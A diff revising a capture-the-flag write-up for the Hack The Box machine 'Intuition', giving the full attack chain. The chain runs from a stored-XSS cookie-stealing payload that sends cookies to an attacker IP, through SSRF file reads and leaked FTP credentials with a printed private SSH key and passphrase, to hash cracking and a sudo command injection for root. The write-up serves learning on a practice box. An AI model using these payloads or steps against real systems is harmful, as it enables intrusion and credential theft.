@@ -6,13 +6,15 @@ thumbnail: https://labs.hackthebox.com/storage/avatars/464537cc0d3e9962fc598767b
 active: false
 ---
 
+Intuition is a Hard Linux box, and a long one. It opens with stored XSS and a forged admin cookie on an internal dashboard, pivots through an SSRF that reads the app's source and leaks FTP credentials, and from there works through an encrypted SSH key, cracked database hashes, a password caught in Suricata logs, and finally a command injection in a `sudo` Ansible runner to reach root.
+
 # Web Enumeration
 
-Running wfuzz we can find more subdombains, go to [http://dashboard.comprezzor.htb/](http://dashboard.comprezzor.htb/)
+wfuzz turns up more subdomains, including [http://dashboard.comprezzor.htb/](http://dashboard.comprezzor.htb/)
 
-Navigating through the pages we easily find a report page: [http://report.comprezzor.htb/report_bug](http://report.comprezzor.htb/report_bug)
+There's a bug-report page at [http://report.comprezzor.htb/report_bug](http://report.comprezzor.htb/report_bug)
 
-Payload, eval a decoded base64 string for multiline code
+Anything submitted there is viewed by a logged-in user, so it's a stored-XSS target. The payload steals their cookie, base64-encoded to keep it on one line:
 
 ```html
 <img src="x" onerror="eval(atob('ZmV0Y2goJ2h0dHA6Ly8xMC4xMC4xNS42NDo4MDAwL2Nvb2tpZT9jPScrYnRvYShkb2N1bWVudC5jb29raWUpKQ=='))">
@@ -20,14 +22,14 @@ Payload, eval a decoded base64 string for multiline code
 
 Cookie: `user_data=eyJ1c2VyX2lkIjogMiwgInVzZXJuYW1lIjogImFkYW0iLCAicm9sZSI6ICJ3ZWJkZXYifXw1OGY2ZjcyNTMzOWNlM2Y2OWQ4NTUyYTEwNjk2ZGRlYmI2OGIyYjU3ZDJlNTIzYzA4YmRlODY4ZDNhNzU2ZGI4`
 
-Set report priority to high, second cookie:
+That first cookie belongs to a `webdev` user. Raising a report to high priority puts it in front of an admin instead, whose cookie comes back:
 `user_data=eyJ1c2VyX2lkIjogMSwgInVzZXJuYW1lIjogImFkbWluIiwgInJvbGUiOiAiYWRtaW4ifXwzNDgyMjMzM2Q0NDRhZTBlNDAyMmY2Y2M2NzlhYzlkMjZkMWQxZDY4MmM1OWM2MWNmYmVhMjlkNzc2ZDU4OWQ5`
 
 # Report SSRF
 
-The generate report page is weak to SSRF: [https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery](https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery)
+The admin dashboard's "create PDF report" feature fetches a URL server-side and is vulnerable to SSRF: [https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery](https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery)
 
-We can read files like so:
+The `file://` scheme isn't blocked, so it doubles as a local file read:
 
 ```shell
 $ file:///etc/passwd
@@ -47,7 +49,7 @@ timesync:x:104:105:systemd Time Synchronization,,,:/run/systemd:/usr/sbin/nologi
 daemon,,,:/run/avahi-daemon:/usr/sbin/nologin geoclue:x:106:111::/var/lib/geoclue:/usr/sbin/nologin
 ```
 
-Print out environ:
+Read the process environment:
 
 ```shell
 $ file:///proc/self/environ
@@ -63,7 +65,7 @@ PWD=/app
 PYTHON_GET_PIP_SHA256=394be00f13fa1b9aaa47e911bdb59a09c3b2986472130f30aa0bfaf7f3980637
 ```
 
-Print out cmdline:
+And the command line, to find where the app lives:
 
 ```shell
 $ file:///proc/self/cmdline
@@ -71,7 +73,7 @@ $ file:///proc/self/cmdline
 python3/app/code/app.py
 ```
 
-Then print out `app.py`
+Then pull the app's entry point, `app.py`:
 
 ```shell
 $ file:///app/code/app.py
@@ -86,9 +88,9 @@ app.register_blueprint(dashboard_bp, subdomain='dashboard') if __name__ == '__ma
 host="0.0.0.0", port=80)
 ```
 
-We can look at the auth file using: `file:///app/code/auth/auth.py`, it doesn't have much.
+`file:///app/code/auth/auth.py` doesn't hold much.
 
-Similarly we can look at `dashboard.py`
+The interesting one is `dashboard.py`:
 
 ```python
 from flask import Blueprint, request, render_template, flash, redirect, url_for, send_file from blueprints.auth.auth_utils import admin_required, login_required, deserialize_user_data from
@@ -122,9 +124,9 @@ open(backup_filename, 'rb') as file: ftp.storbinary(f'STOR {backup_filename}', f
 Exception as e: flash(f'Error: {str(e)}', 'error') return redirect(url_for('dashboard.dashboard'))
 ```
 
-Towards the bottom you see it reference FTP, you can view the FTP server.
+Near the bottom, the backup routine logs into an FTP server with hardcoded credentials (`ftp_admin` / `u3jai8y71s2`), and the SSRF can reach that too:
 
-Pretty straight forward:
+It lists a few files:
 
 ```shell
 $ ftp://ftp_admin:u3jai8y71s2@ftp.local/
@@ -133,7 +135,7 @@ $ ftp://ftp_admin:u3jai8y71s2@ftp.local/
 rw-r--r-- 1 root root 1732 May 02 04:15 welcome_note.txt
 ```
 
-Then of course get the `private-8297.key`
+Grab the private key, `private-8297.key`:
 
 ```shell
 $ ftp://ftp_admin:u3jai8y71s2@ftp.local/private-8297.key
@@ -179,7 +181,7 @@ XxwXArPr6+HQe9hZSjI2hjYC2OU=
 -----END OPENSSH PRIVATE KEY-----
 ```
 
-We can find the passphrase by doing:
+The welcome note next to it carries the key's passphrase:
 
 ```shell
 $ ftp://ftp_admin:u3jai8y71s2@ftp.local/welcome_note.pdf
@@ -201,7 +203,7 @@ your exceptional contributions. Together, we will continue to achieve great thin
 further information, please feel free to me at adam@comprezzor.htb. Best regards, Adam
 ```
 
-Using this generate the public key which reveals the user:
+Deriving the public key reveals the owner, `dev_acc`:
 
 ```shell
 $ ssh-keygen -y -f ./priv.key
@@ -211,14 +213,14 @@ ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDfUe6nu6udKETqHA3v4sOjhIA4sxSwJOpWJsS//l6K
 
 # User dev_acc
 
-Now ssh into the machine:
+SSH in with the key and passphrase:
 
 ```shell
 $ ssh dev_acc@comprezzor.htb -i dev_acc.key
 Enter passphrase for key 'dev_acc.key': Y27SH19HDIWD
 ```
 
-After running linpeas we find some sqlite db files, noteably: `www/app/blueprints/auth/users.db`
+linpeas points at some SQLite databases, notably `www/app/blueprints/auth/users.db`:
 
 ```shell
 sqlite3> select * from users;
@@ -226,22 +228,22 @@ sqlite3> select * from users;
 2|adam|sha256$Z7bcBO9P43gvdQWp$a67ea5f8722e69ee99258f208dc56a1d5d631f287106003595087cf42189fc43|webdev
 ```
 
-Fails to crack 'admin' but can crack 'adam':
+The `admin` hash won't crack, but `adam`'s does:
 
 ```shell
 $ hashcat -a 0 -m 30120 'sha256$Z7bcBO9P43gvdQWp$a67ea5f8722e69ee99258f208dc56a1d5d631f287106003595087cf42189fc43' /usr/share/wordlists/rockyou.txt
 adam gray
 ```
 
-Using these creds for adam, we can look through FTP again where we find `/runner1/run-tests.sh` which contains the partial password `UHI75GHI****`
+adam's credentials open more of the FTP server, where `/runner1/run-tests.sh` holds a partial password, `UHI75GHI****`
 
-Still fails to crack 'admin' with this pattern.
+Brute-forcing the `admin` hash with that prefix as a mask still gets nowhere:
 
 ```shell
 $ hashcat -a 3 -m 30120 'sha256$nypGJ02XBnkIQK71$f0e11dc8ad21242b550cc8a3c27baaf1022b6522afaadbfa92bd612513e9b606' UHI75GHI?a?a?a?a
 ```
 
-Had to look at the forum for a hint, I had to look at logs in `/var/log/suricata`
+The hint for the next step is in the Suricata IDS logs under `/var/log/suricata`. Grepping them for a username turns up a captured FTP login:
 
 ```shell
 $ zgrep -i lopez /var/log/suricata/*.gz
@@ -252,7 +254,7 @@ $ zgrep -i lopez /var/log/suricata/*.gz
 ./eve.json.8.gz:{"timestamp":"2023-09-28T17:44:48.188361+0000","flow_id":1218304978677234,"in_iface":"ens33","event_type":"ftp","src_ip":"192.168.227.229","src_port":45760,"dest_ip":"192.168.227.13","dest_port":21,"proto":"TCP","tx_id":2,"community_id":"1:hzLyTSoEJFiGcXoVyvk2lbJlaF0=","ftp":{"command":"PASS","command_data":"Lopezz1992%123","completion_code":["230"],"reply":["Login successful."],"reply_received":"yes"}}
 ```
 
-Lopez Password: `Lopezz1992%123`
+One attempt fails and the next succeeds (reply code 230), so lopez's password is `Lopezz1992%123`.
 
 # User lopez
 
@@ -268,9 +270,9 @@ User lopez may run the following commands on intuition:
     (ALL : ALL) /opt/runner2/runner2
 ```
 
-After seeing runner2 we'll go back to Adam's FTP, where you find `/runner1/runner1.c` to look at source code and learn more.
+`runner2` is the target. Back in adam's FTP there's `/runner1/runner1.c`, the source of an earlier version, which explains how it works.
 
-Inside there is a hash, so we can try cracking it against that pattern and get a password:
+It contains a hash, which cracks against the `UHI75GHI` mask to a full auth code:
 
 ```shell
 $ hashcat -a 3 -m 0 '0feda17076d793c2ef2870d7427ad4ed' UHI75GHI?a?a?a?a
@@ -279,13 +281,13 @@ UHI75GHINKOP
 
 # Root
 
-Runner works with "Ansible", which is an "IT automation engine."
+`runner2` wraps `ansible-galaxy`, Ansible's role installer.
 
-`runner1.c` tells us some info, but it's clearly not the same code for the `runner2` binary. If we create a dummy .json file, we get errors not present in `runner1.c`.
+The C source is close but not identical to the `runner2` binary; a dummy JSON file produces errors that aren't in `runner1.c`.
 
-Using "Binary Ninja" we can disassemble the binary and see how `.json` file is interpreted.
+Disassembling `runner2` in Binary Ninja shows how it parses the JSON:
 
-Payload:
+A valid request looks like this:
 
 ```json
 {
@@ -297,7 +299,7 @@ Payload:
 }
 ```
 
-If we do a dummy `.tar` file it'll spit this out:
+Pointing it at a dummy `.tar` fails on a missing meta file:
 
 ```shell
 $ sudo /opt/runner2/runner2 ~/payload.json
@@ -307,9 +309,9 @@ Starting galaxy role install process
 ERROR! - you can use --ignore-errors to skip failed roles and finish processing the list.
 ```
 
-So make a tar file with `/meta/main.yml` and now it's valid.
+Adding a `meta/main.yml` to the tar makes it a valid role.
 
-Referencing `runner1.c` we can see a possible avenue for injection with roleURL (ansible.tar).
+`runner1.c` shows where it's exploitable: the role name is passed straight into a shell command.
 
 ```c
 void installRole(const char * roleURL) {
@@ -319,7 +321,7 @@ void installRole(const char * roleURL) {
 }
 ```
 
-We can then add our injection as the name and path of our `.tar` file like so:
+So append a command to the `role_file` value, and it runs when `ansible-galaxy` is called:
 
 ```json
 {
@@ -331,7 +333,7 @@ We can then add our injection as the name and path of our `.tar` file like so:
 }
 ```
 
-Rooted:
+That runs as root:
 
 ```shell
 $ sudo /opt/runner2/runner2 ~/payload.json
